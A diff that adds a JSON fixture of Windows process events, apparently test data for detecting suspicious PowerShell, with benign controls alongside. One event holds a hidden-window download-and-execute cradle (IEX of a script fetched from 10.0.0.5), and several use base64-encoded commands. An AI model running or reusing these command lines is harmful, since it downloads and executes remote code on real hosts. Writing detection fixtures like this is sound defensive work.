@@ -1,0 +1,39 @@
+{
+  "events": [
+    {
+      "_id": "e1_short_enc_powershell",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -enc SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0AA=="
+    },
+    {
+      "_id": "e2_full_encodedcommand_powershell",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -EncodedCommand SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0AA=="
+    },
+    {
+      "_id": "e3_pwsh_hidden_window",
+      "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+      "CommandLine": "pwsh.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/x.ps1')\""
+    },
+    {
+      "_id": "e4_benign_cmd",
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "cmd.exe /c dir C:\\Users"
+    },
+    {
+      "_id": "e5_pwsh_short_enc",
+      "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+      "CommandLine": "pwsh.exe -enc SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0AA=="
+    },
+    {
+      "_id": "e6_legit_admin_script",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -File C:\\scripts\\nightly_backup.ps1 -Verbose"
+    },
+    {
+      "_id": "e7_benign_notepad",
+      "Image": "C:\\Windows\\System32\\notepad.exe",
+      "CommandLine": "notepad.exe C:\\Users\\alice\\notes.txt"
+    }
+  ]
+}
